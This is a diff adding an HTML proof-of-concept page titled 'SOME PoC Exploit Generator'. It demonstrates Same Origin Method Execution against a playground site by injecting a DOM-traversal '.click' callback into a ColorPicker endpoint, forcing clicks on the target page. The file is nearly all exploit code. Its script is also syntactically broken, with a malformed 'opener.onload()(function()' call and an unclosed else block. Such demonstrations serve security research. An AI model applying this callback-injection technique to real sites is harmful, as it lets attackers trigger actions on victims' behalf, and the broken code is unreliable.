@@ -1,0 +1,22 @@
+<html>
+	<body>
+	<h1 id="popuplink"></h1>
+	</body>
+	<script>
+	// -- SOME PoC Exploit Generator - By Ben Hayak --
+	if (location.hash != "#SOMEstep1") {
+		var anchor = document.createElement('a');
+		anchor.innerText = "Click to Exploit";
+		anchor.href = "#SOMEstep1";
+		anchor.onclick = function() {
+			window.open("#SOMEstep1");
+			location.replace("https://someattack.com/Playground/");
+		};
+		document.getElementById('popuplink').appendChild(anchor);
+	}
+	else {
+    opener.onload()(function() {
+			location.replace('https://someattack.com/Playground/ColorPicker?&callback=document.lastElementChild.lastElementChild.firstElementChild.lastElementChild.lastElementChild.lastElementChild.firstElementChild.firstElementChild.click');
+		});
+	</script>
+</html>
